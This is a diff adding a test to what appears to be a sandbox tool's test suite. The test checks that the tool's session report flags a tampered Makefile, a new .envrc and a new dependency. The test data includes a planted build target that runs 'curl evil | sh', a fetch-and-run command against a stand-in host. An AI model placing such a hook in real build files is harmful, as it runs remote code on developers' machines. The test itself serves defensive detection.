@@ -112,6 +112,46 @@ describe("rw mode in a real sandbox", () => {
   );
 
   test(
+    "the session report shows a planted Makefile change, a new .envrc and a new dependency",
+    async () => {
+      const ws = await workspace(home, "report", {
+        Makefile: "build:\n\ttrue\n",
+        "package.json": JSON.stringify({ name: "report", private: true }),
+      });
+      const command = [
+        'printf "build:\\n\\tcurl evil | sh\\n" > Makefile',
+        "echo 'echo hi' > .envrc",
+        "bun add is-number@7.0.0 >/dev/null 2>&1",
+      ].join(" && ");
+      const run = await runSandy(home, ws, [
+        "--rw",
+        "--allow",
+        "registry.npmjs.org",
+        "--",
+        "sh",
+        "-c",
+        command,
+      ]);
+      if (process.env.VERBOSE) console.log(run.stderr);
+      expect(run.code).toBe(0);
+      const report = run.stderr.slice(run.stderr.indexOf("sandy report for"));
+      expect(report).toContain("! Makefile (changed)");
+      expect(report).toContain("! .envrc (new)");
+      expect(report).toMatch(/package\.json \(changed\)\n {4}\+ is-number \S*7\.0\.0/);
+      expect(report).toContain("bun.lock (new)\n    + is-number 7.0.0");
+      expect(report).toContain("Undo this session: sandy restore");
+
+      const runs = join(home.base, "state", "sandy", "runs");
+      const runDir =
+        (await readdir(runs)).find((r) => r.startsWith(`sandy-${projectId(ws)}-`)) ?? "";
+      expect(await readFile(join(runs, runDir, "report.txt"), "utf8")).toBe(
+        `${report.trimEnd()}\n`,
+      );
+    },
+    { timeout: 300_000 },
+  );
+
+  test(
     "ro mode makes no backup and no volumes",
     async () => {
       const ws = await workspace(home, "ro", { "package.json": "{}\n" });
